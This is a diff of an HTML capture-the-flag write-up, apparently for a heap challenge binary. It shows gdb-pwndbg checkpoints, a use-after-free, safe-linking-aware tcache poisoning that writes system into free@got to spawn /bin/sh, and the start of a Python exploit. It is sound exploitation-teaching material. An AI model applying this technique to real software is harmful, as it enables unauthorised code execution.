+<span class="line"><span style="color:#6A5C49;--shiki-dark:#97A0AE">          *(</span><span style="color:#A33218;--shiki-dark:#E0836C">size_t</span><span style="color:#6A5C49;--shiki-dark:#97A0AE"> *)(&#x26;</span><span style="color:#2C5373;--shiki-dark:#8AB4D4">DAT_004040c8 </span><span style="color:#6A5C49;--shiki-dark:#97A0AE">+</span><span style="color:#6A5C49;--shiki-dark:#97A0AE"> (</span><span style="color:#A33218;--shiki-dark:#E0836C">long</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">)</span><span style="color:#2C5373;--shiki-dark:#8AB4D4">iVar2 </span><span style="color:#6A5C49;--shiki-dark:#97A0AE">*</span><span style="color:#A33218;--shiki-dark:#E0836C"> 0x</span><span style="color:#7A5408;--shiki-dark:#D9B26A">18</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">));</span></span>
+<span class="line"><span style="color:#2C5373;--shiki-dark:#8AB4D4">    putchar</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">(</span><span style="color:#7A5408;--shiki-dark:#D9B26A">10</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">);</span></span>
+<span class="line"><span style="color:#6A5C49;--shiki-dark:#97A0AE">  }</span></span>
+<span class="line"><span style="color:#A33218;--shiki-dark:#E0836C">  if</span><span style="color:#6A5C49;--shiki-dark:#97A0AE"> (</span><span style="color:#241F19;--shiki-dark:#D9D4C8">lVar1 </span><span style="color:#6A5C49;--shiki-dark:#97A0AE">!=</span><span style="color:#6A5C49;--shiki-dark:#97A0AE"> *(</span><span style="color:#A33218;--shiki-dark:#E0836C">long</span><span style="color:#6A5C49;--shiki-dark:#97A0AE"> *)(</span><span style="color:#241F19;--shiki-dark:#D9D4C8">in_FS_OFFSET </span><span style="color:#6A5C49;--shiki-dark:#97A0AE">+</span><span style="color:#A33218;--shiki-dark:#E0836C"> 0x</span><span style="color:#7A5408;--shiki-dark:#D9B26A">28</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">))</span><span style="color:#2C5373;--shiki-dark:#8AB4D4"> __stack_chk_fail</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">();</span></span>
+<span class="line"><span style="color:#6A5C49;--shiki-dark:#97A0AE">}</span></span></code></pre></div>
+<p><code>show</code> reads the same freed chunk, which is the leak primitive.</p>
+<p>A second <code>delete</code> on the same slot reaches <code>free</code> again. glibc catches that one: my local run aborted with <code>free(): double free detected in tcache 2</code>. The useful bug is the dangling slot, not a free-twice shortcut.</p>
+<h2 id="3-memory-layout">3. Memory layout</h2>
+<h3 id="stack">Stack</h3>
+<p>The only stack buffer in the path is the number reader <code>FUN_00401302</code>. Ghidra
+shows <code>read(0, local_38, 0x1f)</code> and a canary check; <code>gdb-pwndbg</code> at the read
+call shows this frame:</p>
+<div class="code" data-lang="text" data-kind="terminal"><div class="code-cap"><span>gdb-pwndbg: read inside FUN_00401302</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="transcript"><code>pwndbg&gt; info registers rbp rsp rip
+rbp            0x7fffffffe6b0      0x7fffffffe6b0
+rsp            0x7fffffffe670      0x7fffffffe670
+rip            0x40134e            0x40134e
+pwndbg&gt; telescope $rsp 6
+00:0000│ <span style="font-weight:700">rsp    </span> <span style="color:#cdcd00">0x7fffffffe670</span> ◂— 0
+01:0008│-038     <span style="color:#cdcd00">0x7fffffffe678</span> ◂— 0
+02:0010│ <span style="font-weight:700">rax rsi</span> <span style="color:#cdcd00">0x7fffffffe680</span> ◂— 0
+... ↓            3 skipped
+pwndbg&gt; x/8gx $rbp-0x30
+0x7fffffffe680:	0x0000000000000000	0x0000000000000000
+0x7fffffffe690:	0x0000000000000000	0x0000000000000000
+0x7fffffffe6a0:	0x0000000000000000	0xca2abb7f114cdf00
+0x7fffffffe6b0:	0x00007fffffffe6d0	0x00000000004018e6</code></pre></div>
+<p><code>rbp</code> is <code>0x7fffffffe6b0</code>, so the read lands at <code>rbp-0x30 = 0x7fffffffe680</code>.
+The canary is at <code>rbp-0x8</code> and the saved return address is <code>0x4018e6</code>, the
+instruction after the read in <code>main</code>. The read is capped at 31 bytes, so this
+frame is not the bug. It matters for one practical reason: the menu uses raw
+<code>read</code>, not <code>fgets</code>, so two queued answers can be swallowed by one call. The
+exploit waits for each prompt.</p>
+<h3 id="slot-table">Slot table</h3>
+<p>GDB shows the global table after the four initial allocations. <code>x/24gx</code> prints
+three qwords per slot: pointer, size, and <code>used</code> plus padding.</p>
+<div class="code" data-lang="text" data-kind="terminal"><div class="code-cap"><span>gdb-pwndbg: x/24gx 0x4040c0 after four allocations</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="transcript"><code><span class="line"><span class="g-prompt">pwndbg&gt; </span>x/24gx <span class="g-addr">0x4040c0</span></span>
+<span class="line"><span class="g-addr">0x4040c0</span>:	0x00000000004052a0	0x0000000000000500</span>
+<span class="line"><span class="g-addr">0x4040d0</span>:	0x0000000000000001	0x00000000004057b0</span>
+<span class="line"><span class="g-addr">0x4040e0</span>:	0x0000000000000080	0x0000000000000001</span>
+<span class="line"><span class="g-addr">0x4040f0</span>:	0x0000000000405840	0x0000000000000080</span>
+<span class="line"><span class="g-addr">0x404100</span>:	0x0000000000000001	0x00000000004058d0</span>
+<span class="line"><span class="g-addr">0x404110</span>:	0x0000000000000080	0x0000000000000001</span>
+<span class="line"><span class="g-addr">0x404120</span>:	0x0000000000000000	0x0000000000000000</span>
+<span class="line"><span class="g-addr">0x404130</span>:	0x0000000000000000	0x0000000000000000</span>
+<span class="line"><span class="g-addr">0x404140</span>:	0x0000000000000000	0x0000000000000000</span>
+<span class="line"><span class="g-addr">0x404150</span>:	0x0000000000000000	0x0000000000000000</span>
+<span class="line"><span class="g-addr">0x404160</span>:	0x0000000000000000	0x0000000000000000</span>
+<span class="line"><span class="g-addr">0x404170</span>:	0x0000000000000000	0x0000000000000000</span></code></pre></div>
+<p>The pointer stays in the table after <code>delete</code>, which is what makes the UAF
+reachable.</p>
+<h3 id="heap">Heap</h3>
+<p><code>vmmap</code> places the heap at <code>0x405000</code>, and <code>bins</code> is empty before any free.
+The chunk headers show the request-to-chunk rounding:</p>
+<div class="code" data-lang="text" data-kind="terminal"><div class="code-cap"><span>gdb-pwndbg: after four allocations (checkpoint A)</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="transcript"><code>pwndbg&gt; vmmap
+LEGEND: <span style="color:#cdcd00">STACK</span> | <span style="color:#0000ee">HEAP</span> | <span style="color:#cd0000">CODE</span> | <span style="color:#cd00cd">DATA</span> | <span style="color:#cd0000">WX</span> | RODATA
+             Start                End Perm     Size  Offset File (set vmmap-prefer-relpaths on)
+<span style="color:#cd00cd">          0x3fe000           0x3ff000 rw-p     1000       0 note_manager_patched</span>
+          0x400000           0x401000 r--p     1000    1000 note_manager_patched
+<span style="color:#cd0000">          0x401000           0x402000 r-xp     1000    2000 note_manager_patched</span>
+          0x402000           0x403000 r--p     1000    3000 note_manager_patched
+          0x403000           0x404000 r--p     1000    3000 note_manager_patched
+<span style="color:#cd00cd">          0x404000           0x405000 rw-p     1000    4000 note_manager_patched</span>
+<span style="color:#0000ee">          0x405000           0x426000 rw-p    21000       0 [heap]</span>
+    0x7ffff7c00000     0x7ffff7c28000 r--p    28000       0 libc.so.6
+<span style="color:#cd0000">    0x7ffff7c28000     0x7ffff7db1000 r-xp   189000   28000 libc.so.6</span>
+    0x7ffff7db1000     0x7ffff7e00000 r--p    4f000  1b1000 libc.so.6
+    0x7ffff7e00000     0x7ffff7e04000 r--p     4000  1ff000 libc.so.6
+<span style="color:#cd00cd">    0x7ffff7e04000     0x7ffff7e06000 rw-p     2000  203000 libc.so.6</span>
+<span style="color:#cd00cd">    0x7ffff7e06000     0x7ffff7e13000 rw-p     d000       0 [anon_7ffff7e06]</span>
+<span style="color:#cd00cd">    0x7ffff7fb8000     0x7ffff7fbd000 rw-p     5000       0 [anon_7ffff7fb8]</span>
+    0x7ffff7fbd000     0x7ffff7fc1000 r--p     4000       0 [vvar]
+    0x7ffff7fc1000     0x7ffff7fc3000 r--p     2000       0 [vvar_vclock]
+<span style="color:#cd0000">    0x7ffff7fc3000     0x7ffff7fc5000 r-xp     2000       0 [vdso]</span>
+    0x7ffff7fc5000     0x7ffff7fc6000 r--p     1000       0 ld-linux-x86-64.so.2
+<span style="color:#cd0000">    0x7ffff7fc6000     0x7ffff7ff1000 r-xp    2b000    1000 ld-linux-x86-64.so.2</span>
+    0x7ffff7ff1000     0x7ffff7ffb000 r--p     a000   2c000 ld-linux-x86-64.so.2
+    0x7ffff7ffb000     0x7ffff7ffd000 r--p     2000   36000 ld-linux-x86-64.so.2
+<span style="color:#cd00cd">    0x7ffff7ffd000     0x7ffff7fff000 rw-p     2000   38000 ld-linux-x86-64.so.2</span>
+<span style="color:#cdcd00">    0x7ffffffde000     0x7ffffffff000 rw-p    21000       0 [stack]</span>
+pwndbg&gt; bins
+<span style="color:#0000ee">tcachebins</span>
+<span style="color:#cdcd00">empty</span>
+<span style="color:#0000ee">fastbins</span>
+<span style="color:#cdcd00">empty</span>
+<span style="color:#0000ee">unsortedbin</span>
+<span style="color:#cdcd00">empty</span>
+<span style="color:#0000ee">smallbins</span>
+<span style="color:#cdcd00">empty</span>
+<span style="color:#0000ee">largebins</span>
+<span style="color:#cdcd00">empty</span>
+pwndbg&gt; x/2gx 0x405290
+0x405290:	0x0000000000000000	0x0000000000000511
+pwndbg&gt; x/2gx 0x4057a0
+0x4057a0:	0x0000000000000000	0x0000000000000091
+pwndbg&gt; x/2gx 0x405830
+0x405830:	0x0000000000000000	0x0000000000000091
+pwndbg&gt; x/2gx 0x4058c0
+0x4058c0:	0x0000000000000000	0x0000000000000091</code></pre></div>
+<p>The same state as a table, for reference (summary, not debugger output):</p>
+<table>
+<thead>
+<tr>
+<th>allocation</th>
+<th>request</th>
+<th>chunk size</th>
+<th>user pointer</th>
+<th>header</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>0</td>
+<td>0x500</td>
+<td>0x510</td>
+<td>0x4052a0</td>
+<td>0x405290</td>
+</tr>
+<tr>
+<td>1</td>
+<td>0x80</td>
+<td>0x90</td>
+<td>0x4057b0</td>
+<td>0x4057a0</td>
+</tr>
+<tr>
+<td>2</td>
+<td>0x80</td>
+<td>0x90</td>
+<td>0x405840</td>
+<td>0x405830</td>
+</tr>
+<tr>
+<td>3</td>
+<td>0x80</td>
+<td>0x90</td>
+<td>0x4058d0</td>
+<td>0x4058c0</td>
+</tr>
+</tbody>
+</table>
+<h2 id="4-vulnerability">4. Vulnerability</h2>
+<p>The vulnerability is the missing cleanup in <code>delete</code>, visible in the
+decompilation above. Consequences:</p>
 <ul>
-<li><strong>UAF read.</strong> <code>show</code> after <code>delete</code> returns the freed chunk’s contents: a tcache <code>fd</code> and <code>key</code>, or a <code>main_arena</code> pointer for an unsorted-bin chunk.</li>
-<li><strong>UAF write.</strong> <code>edit</code> after <code>delete</code> rewrites the freed chunk’s <code>fd</code>, which is tcache poisoning.</li>
-<li><strong>Stale size.</strong> <code>edit</code> and <code>show</code> trust the stored size. If the slot is freed and the memory is later reused by a smaller allocation, the old slot still reads and writes the larger size.</li>
+<li><strong>UAF read.</strong> <code>show</code> after <code>delete</code> returns the freed chunk’s contents: a
+tcache <code>fd</code>/<code>key</code>, or a <code>main_arena</code> pointer for an unsorted-bin chunk.</li>
+<li><strong>UAF write.</strong> <code>edit</code> after <code>delete</code> rewrites the freed chunk’s <code>fd</code>, which
+is tcache poisoning.</li>
+<li><strong>Stale size.</strong> <code>edit</code>/<code>show</code> trust the stored size, so a freed large chunk
+reused by a smaller allocation can still be read or written with the old,
+larger length.</li>
 </ul>
-<p>A direct second <code>delete</code> of the same chunk is a different story: glibc’s tcache double-free check catches it. In my run the process aborted with <code>free(): double free detected in tcache 2</code>. So the useful bug is the dangling slot, not a free-twice shortcut.</p>
-<p>glibc 2.39 has safe-linking: a tcache <code>fd</code> is stored as <code>ptr ^ (chunk_addr &gt;&gt; 12)</code>. Poisoning requires that key, and the UAF read provides it.</p>
-<h2 id="4-exploitation-strategy">4. Exploitation Strategy</h2>
+<p>A direct second <code>delete</code> on the same slot reaches <code>free</code> again. glibc catches
+that one: my local run aborted with <code>free(): double free detected in tcache 2</code>.
+The useful bug is the dangling slot, not a free-twice shortcut.</p>
+<p>glibc 2.39 uses safe-linking: a tcache <code>fd</code> is stored as
+<code>ptr ^ (chunk_addr &gt;&gt; 12)</code>. Poisoning needs that key, and the UAF read
+provides it.</p>
+<h3 id="bin-transitions">Bin transitions</h3>
+<p>The real checkpoints, in order.</p>
+<p>After <code>delete(0)</code>, the <code>0x500</code> chunk is in the unsorted bin:</p>
+<div class="code" data-lang="text" data-kind="terminal"><div class="code-cap"><span>gdb-pwndbg: after delete(0) (checkpoint B)</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="transcript"><code>pwndbg&gt; bins
+<span style="color:#0000ee">tcachebins</span>
+<span style="color:#cdcd00">empty</span>
+<span style="color:#0000ee">fastbins</span>
+<span style="color:#cdcd00">empty</span>
+<span style="color:#0000ee">unsortedbin</span>
+<span style="color:#cdcd00">all</span>:         <span style="color:#0000ee">0x405290</span> —▸ <span style="color:#cd00cd">0x7ffff7e04b20 (main_arena+96)</span> ◂— <span style="color:#0000ee">0x405290</span>
+<span style="color:#0000ee">smallbins</span>
+<span style="color:#cdcd00">empty</span>
+<span style="color:#0000ee">largebins</span>
+<span style="color:#cdcd00">empty</span>
+pwndbg&gt; telescope 0x405290 4
+00:0000│ <span style="font-weight:700">   </span> <span style="color:#0000ee">0x405290</span> ◂— 0
+01:0008│ <span style="font-weight:700">   </span> <span style="color:#0000ee">0x405298</span> ◂— 0x511
+02:0010│ <span style="font-weight:700">   </span> <span style="color:#0000ee">0x4052a0</span> —▸ <span style="color:#cd00cd">0x7ffff7e04b20 (main_arena+96)</span> —▸ <span style="color:#0000ee">0x405950</span> ◂— 0
+03:0018│ <span style="font-weight:700">   </span> <span style="color:#0000ee">0x4052a8</span> —▸ <span style="color:#cd00cd">0x7ffff7e04b20 (main_arena+96)</span> —▸ <span style="color:#0000ee">0x405950</span> ◂— 0
+pwndbg&gt; x/2gx 0x4057a0
+0x4057a0:	0x0000000000000510	0x0000000000000090</code></pre></div>
+<p><code>bins</code> shows <code>fd = bk = main_arena+96</code>; <code>telescope</code> confirms both pointers at
+<code>0x4052a0</code> and <code>0x4052a8</code>. The next chunk’s header changed too: <code>prev_size</code>
+became <code>0x510</code> and the size dropped from <code>0x91</code> to <code>0x90</code>, because the previous
+chunk is free.</p>
+<p>After <code>delete(2), delete(1)</code> the two <code>0x80</code> chunks are in tcache:</p>
+<div class="code" data-lang="text" data-kind="terminal"><div class="code-cap"><span>gdb-pwndbg: after delete(2), delete(1) (checkpoint C)</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="transcript"><code>pwndbg&gt; bins
+<span style="color:#0000ee">tcachebins</span>
+<span style="color:#cdcd00">0x90</span><span style="color:#cdcd00"> [  2]</span>:  <span style="color:#0000ee">0x4057b0</span> —▸ <span style="color:#0000ee">0x405840</span> ◂— 0
+<span style="color:#0000ee">fastbins</span>
+<span style="color:#cdcd00">empty</span>
+<span style="color:#0000ee">unsortedbin</span>
+<span style="color:#cdcd00">all</span>:         <span style="color:#0000ee">0x405290</span> —▸ <span style="color:#cd00cd">0x7ffff7e04b20 (main_arena+96)</span> ◂— <span style="color:#0000ee">0x405290</span>
+<span style="color:#0000ee">smallbins</span>
+<span style="color:#cdcd00">empty</span>
+<span style="color:#0000ee">largebins</span>
+<span style="color:#cdcd00">empty</span>
+pwndbg&gt; x/2gx 0x4057b0
+0x4057b0:	0x0000000000405c45	0x50990f19317effca
+pwndbg&gt; x/2gx 0x405840
+0x405840:	0x0000000000000405	0x50990f19317effca</code></pre></div>
+<p>The raw <code>fd</code> words show safe-linking: <code>0x405c45 = 0x405840 ^ (0x4057b0 &gt;&gt; 12)</code>
+and <code>0x405 = 0 ^ (0x405840 &gt;&gt; 12)</code>. The high qword is the tcache <code>key</code>.</p>
+<p>After <code>edit(1)</code> rewrites the head’s <code>fd</code> to <code>free@got</code>:</p>
+<div class="code" data-lang="text" data-kind="terminal"><div class="code-cap"><span>gdb-pwndbg: after edit(1) poisons the list (checkpoint D)</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="transcript"><code>pwndbg&gt; bins
+<span style="color:#0000ee">tcachebins</span>
+<span style="color:#cdcd00">0x90</span><span style="color:#cdcd00"> [  2]</span>:  <span style="color:#0000ee">0x4057b0</span> —▸ <span style="color:#cd00cd">0x404000 (free@got[plt])</span> —▸ <span style="color:#cd0000">0x7ffff7cada14 (malloc+740)</span> ◂— <span style="color:rgb(175,215,0)">mov</span><span style="color:rgb(238,238,238)"> </span><span style="color:rgb(95,215,255)">rax</span><span style="color:rgb(238,238,238)">,</span><span style="color:rgb(238,238,238)"> </span><span style="color:rgb(95,215,255)">qword</span><span style="color:rgb(238,238,238)"> </span><span style="color:rgb(95,215,255)">ptr</span><span style="color:rgb(238,238,238)"> </span><span style="color:rgb(238,238,238)">[</span><span style="color:rgb(95,215,255)">rbp</span><span style="color:rgb(238,238,238)"> </span><span style="color:rgb(238,238,238)">-</span><span style="color:rgb(238,238,238)"> </span><span style="color:rgb(175,135,255)">0x28</span><span style="color:rgb(238,238,238)">]</span>
+<span style="color:#0000ee">fastbins</span>
+<span style="color:#cdcd00">empty</span>
+<span style="color:#0000ee">unsortedbin</span>
+<span style="color:#cdcd00">all</span>:         <span style="color:#0000ee">0x405290</span> —▸ <span style="color:#cd00cd">0x7ffff7e04b20 (main_arena+96)</span> ◂— <span style="color:#0000ee">0x405290</span>
+<span style="color:#0000ee">smallbins</span>
+<span style="color:#cdcd00">empty</span>
+<span style="color:#0000ee">largebins</span>
+<span style="color:#cdcd00">empty</span>
+pwndbg&gt; x/2gx 0x4057b0
+0x4057b0:	0x0000000000404405	0x50990f19317effca
+pwndbg&gt; x/gx 0x404000
+0x404000 &lt;free@got.plt&gt;:	0x00007ffff7cade10</code></pre></div>
+<p><code>bins</code> decodes the list as <code>0x4057b0 → 0x404000 (free@got[plt])</code>. The stored
+word is <code>0x404405 = 0x404000 ^ 0x405</code>, and <code>free@got</code> still holds the real
+<code>free</code> at <code>0x7ffff7cade10</code>.</p>
+<p>After <code>add(4)</code> pops the head for the command string:</p>
+<div class="code" data-lang="text" data-kind="terminal"><div class="code-cap"><span>gdb-pwndbg: after add(4) (checkpoint E)</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="transcript"><code>pwndbg&gt; bins
+<span style="color:#0000ee">tcachebins</span>
+<span style="color:#cdcd00">0x90</span><span style="color:#cdcd00"> [  1]</span>:  <span style="color:#cd00cd">0x404000 (free@got[plt])</span> —▸ <span style="color:#cd0000">0x7ffff7cada14 (malloc+740)</span> ◂— <span style="color:rgb(175,215,0)">mov</span><span style="color:rgb(238,238,238)"> </span><span style="color:rgb(95,215,255)">rax</span><span style="color:rgb(238,238,238)">,</span><span style="color:rgb(238,238,238)"> </span><span style="color:rgb(95,215,255)">qword</span><span style="color:rgb(238,238,238)"> </span><span style="color:rgb(95,215,255)">ptr</span><span style="color:rgb(238,238,238)"> </span><span style="color:rgb(238,238,238)">[</span><span style="color:rgb(95,215,255)">rbp</span><span style="color:rgb(238,238,238)"> </span><span style="color:rgb(238,238,238)">-</span><span style="color:rgb(238,238,238)"> </span><span style="color:rgb(175,135,255)">0x28</span><span style="color:rgb(238,238,238)">]</span>
+<span style="color:#0000ee">fastbins</span>
+<span style="color:#cdcd00">empty</span>
+<span style="color:#0000ee">unsortedbin</span>
+<span style="color:#cdcd00">all</span>:         <span style="color:#0000ee">0x405290</span> —▸ <span style="color:#cd00cd">0x7ffff7e04b20 (main_arena+96)</span> ◂— <span style="color:#0000ee">0x405290</span>
+<span style="color:#0000ee">smallbins</span>
+<span style="color:#cdcd00">empty</span>
+<span style="color:#0000ee">largebins</span>
+<span style="color:#cdcd00">empty</span>
+pwndbg&gt; x/2gx 0x4057b0
+0x4057b0:	0x0068732f6e69622f	0x0000000000000000</code></pre></div>
+<p>The tcache head is now <code>free@got</code>, and chunk 1 contains <code>/bin/sh</code>.</p>
+<p>After <code>add(5)</code> writes <code>system</code> into <code>free@got</code>:</p>
+<div class="code" data-lang="text" data-kind="terminal"><div class="code-cap"><span>gdb-pwndbg: after add(5) (checkpoint F)</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="transcript"><code>pwndbg&gt; bins
+<span style="color:#0000ee">tcachebins</span>
+<span style="color:#cdcd00">0x90</span><span style="color:#cdcd00"> [  0]</span>:  <span style="color:#cd0000">0x7ffff7cada14 (malloc+740)</span> ◂— <span style="color:rgb(175,215,0)">mov</span><span style="color:rgb(238,238,238)"> </span><span style="color:rgb(95,215,255)">rax</span><span style="color:rgb(238,238,238)">,</span><span style="color:rgb(238,238,238)"> </span><span style="color:rgb(95,215,255)">qword</span><span style="color:rgb(238,238,238)"> </span><span style="color:rgb(95,215,255)">ptr</span><span style="color:rgb(238,238,238)"> </span><span style="color:rgb(238,238,238)">[</span><span style="color:rgb(95,215,255)">rbp</span><span style="color:rgb(238,238,238)"> </span><span style="color:rgb(238,238,238)">-</span><span style="color:rgb(238,238,238)"> </span><span style="color:rgb(175,135,255)">0x28</span><span style="color:rgb(238,238,238)">]</span>
+<span style="color:#0000ee">fastbins</span>
+<span style="color:#cdcd00">empty</span>
+<span style="color:#0000ee">unsortedbin</span>
+<span style="color:#cdcd00">all</span>:         <span style="color:#0000ee">0x405290</span> —▸ <span style="color:#cd00cd">0x7ffff7e04b20 (main_arena+96)</span> ◂— <span style="color:#0000ee">0x405290</span>
+<span style="color:#0000ee">smallbins</span>
+<span style="color:#cdcd00">empty</span>
+<span style="color:#0000ee">largebins</span>
+<span style="color:#cdcd00">empty</span>
+pwndbg&gt; x/gx 0x404000
+0x404000 &lt;free@got.plt&gt;:	0x00007ffff7c58750</code></pre></div>
+<p>The tcache count is zero and <code>free@got</code> holds <code>0x7ffff7c58750</code>, i.e.
+<code>0x7ffff7c00000 + 0x58750</code> (<code>system</code>). The next <code>free</code> on the <code>"/bin/sh"</code>
+chunk runs it.</p>
+<p>Summary of the same sequence (my explanation, not debugger output):</p>
+<table>
+<thead>
+<tr>
+<th>Stage</th>
+<th>Operation</th>
+<th>tcache 0x90</th>
+<th>unsorted bin</th>
+<th>What it gives</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>1</td>
+<td>four <code>add</code>s</td>
+<td>empty</td>
+<td>empty</td>
+<td>stable layout, <code>0x500</code> chunk above tcache size</td>
+</tr>
+<tr>
+<td>2</td>
+<td><code>delete(0)</code></td>
+<td>empty</td>
+<td><code>0x405290</code></td>
+<td>libc base</td>
+</tr>
+<tr>
+<td>3</td>
+<td><code>delete(2)</code>, <code>delete(1)</code></td>
+<td><code>0x4057b0 → 0x405840 → 0</code></td>
+<td>unchanged</td>
+<td>heap page for safe-linking</td>
+</tr>
+<tr>
+<td>4</td>
+<td><code>edit(1, ...)</code></td>
+<td><code>0x4057b0 → free@got</code></td>
+<td>unchanged</td>
+<td>poisoned list</td>
+</tr>
+<tr>
+<td>5</td>
+<td><code>add(4)</code></td>
+<td><code>free@got</code></td>
+<td>unchanged</td>
+<td>chunk 1 reused for <code>"/bin/sh"</code></td>
+</tr>
+<tr>
+<td>6</td>
+<td><code>add(5)</code></td>
+<td>empty</td>
+<td>unchanged</td>
+<td><code>system</code> in <code>free@got</code></td>
+</tr>
+<tr>
+<td>7</td>
+<td><code>delete(4)</code></td>
+<td>—</td>
+<td>—</td>
+<td><code>free</code> runs <code>system</code></td>
+</tr>
+</tbody>
+</table>
+<h2 id="5-exploitation-strategy">5. Exploitation Strategy</h2>
 <ol>
-<li>Allocate a <code>0x500</code> chunk (unsorted bin, not tcache) plus three <code>0x80</code> chunks to keep the heap layout stable.</li>
-<li>Free the <code>0x500</code> chunk and <code>show</code> it. The unsorted-bin <code>fd</code> is a libc pointer at offset <code>0x204b20</code> from the base, so <code>libc.address = leak - 0x204b20</code> for the bundled libc.</li>
-<li>Free chunks 2 and 1, then <code>show</code> chunk 2. Its <code>fd</code> is the safe-linked encoding of a null next pointer, i.e. the chunk page shifted right by 12. Shifting left recovers that page, which is the key for the adjacent chunk 1.</li>
-<li><code>edit</code> chunk 1 (still tcache head) and rewrite its <code>fd</code> to <code>free@got</code>, encoded with the heap page.</li>
-<li>Two allocations pop the tcache list: the first hands back chunk 1 for <code>"/bin/sh"</code>, the second returns <code>free@got</code> for <code>system</code>.</li>
-<li>Delete the note holding <code>"/bin/sh"</code>. <code>free(ptr)</code> now resolves to <code>system</code>, so it runs <code>system("/bin/sh")</code>.</li>
+<li>Allocate a <code>0x500</code> chunk (unsorted bin, not tcache) plus three <code>0x80</code> chunks to keep the layout predictable.</li>
+<li>Free the <code>0x500</code> chunk and <code>show</code> it. Its <code>fd</code> is a libc pointer at offset <code>0x204b20</code>, so <code>libc.address = leak - 0x204b20</code>.</li>
+<li>Free chunks 2 and 1. The tcache <code>0x90</code> list becomes <code>0x4057b0 → 0x405840</code>, and <code>show(2)</code> returns the encoded null pointer, the heap page shifted right by 12.</li>
+<li><code>edit</code> chunk 1 (the tcache head) and rewrite its <code>fd</code> to <code>free@got</code>, encoded with that page.</li>
+<li>Two allocations pop the list: the first returns chunk 1 for <code>"/bin/sh"</code>, the second returns <code>free@got</code> for <code>system</code>.</li>
+<li>Delete the note holding <code>"/bin/sh"</code>. <code>free(ptr)</code> resolves to <code>system</code>, so it runs <code>system("/bin/sh")</code>.</li>
 </ol>
-<p><code>free@got</code> is the target because glibc 2.34 removed <code>__free_hook</code>. Partial RELRO leaves the GOT writable, so the slot can be overwritten.</p>
-<h2 id="5-exploit-development">5. Exploit Development</h2>
-<p>Menu wrappers:</p>
+<p><code>free@got</code> is the target because glibc 2.34 removed <code>__free_hook</code>. Partial RELRO leaves the GOT writable, and the observed address is <code>0x404000</code>.</p>
+<h2 id="6-exploit-development">6. Exploit Development</h2>
+<p>The menu prompt is read with <code>read</code>, so every answer is sent after the corresponding prompt and content is sent without a newline.</p>
 <div class="code" data-lang="python"><div class="code-cap"><span>python</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="shiki shiki-themes w6rst-light w6rst-dark" style="background-color:#f4ecd9;--shiki-dark-bg:#14171c;color:#241f19;--shiki-dark:#d9d4c8" tabindex="0"><code><span class="line"><span style="color:#A33218;--shiki-dark:#E0836C">def</span><span style="color:#2C5373;--shiki-dark:#8AB4D4"> add</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">(</span><span style="color:#6B4A1E;--shiki-dark:#D9C8A8">idx</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">,</span><span style="color:#6B4A1E;--shiki-dark:#D9C8A8"> size</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">,</span><span style="color:#6B4A1E;--shiki-dark:#D9C8A8"> data</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">):</span></span>
 <span class="line"><span style="color:#2C5373;--shiki-dark:#8AB4D4">    sla</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">(</span><span style="color:#A33218;--shiki-dark:#E0836C">b</span><span style="color:#2A6450;--shiki-dark:#96BFA4">'> '</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">,</span><span style="color:#A33218;--shiki-dark:#E0836C"> b</span><span style="color:#2A6450;--shiki-dark:#96BFA4">'1'</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">)</span></span>
 <span class="line"><span style="color:#2C5373;--shiki-dark:#8AB4D4">    sla</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">(</span><span style="color:#A33218;--shiki-dark:#E0836C">b</span><span style="color:#2A6450;--shiki-dark:#96BFA4">'Index: '</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">,</span><span style="color:#5B3F7A;--shiki-dark:#C6B3E0"> str</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">(</span><span style="color:#2C5373;--shiki-dark:#8AB4D4">idx</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">).</span><span style="color:#2C5373;--shiki-dark:#8AB4D4">encode</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">())</span></span>
@@ -62,17 +477,16 @@
 <span class="line"><span style="color:#2C5373;--shiki-dark:#8AB4D4">    sla</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">(</span><span style="color:#A33218;--shiki-dark:#E0836C">b</span><span style="color:#2A6450;--shiki-dark:#96BFA4">'Index: '</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">,</span><span style="color:#5B3F7A;--shiki-dark:#C6B3E0"> str</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">(</span><span style="color:#2C5373;--shiki-dark:#8AB4D4">idx</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">).</span><span style="color:#2C5373;--shiki-dark:#8AB4D4">encode</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">())</span></span>
 <span class="line"><span style="color:#2C5373;--shiki-dark:#8AB4D4">    sa</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">(</span><span style="color:#A33218;--shiki-dark:#E0836C">b</span><span style="color:#2A6450;--shiki-dark:#96BFA4">'Content: '</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">,</span><span style="color:#2C5373;--shiki-dark:#8AB4D4"> data</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">)</span></span>
 <span class="line"></span>
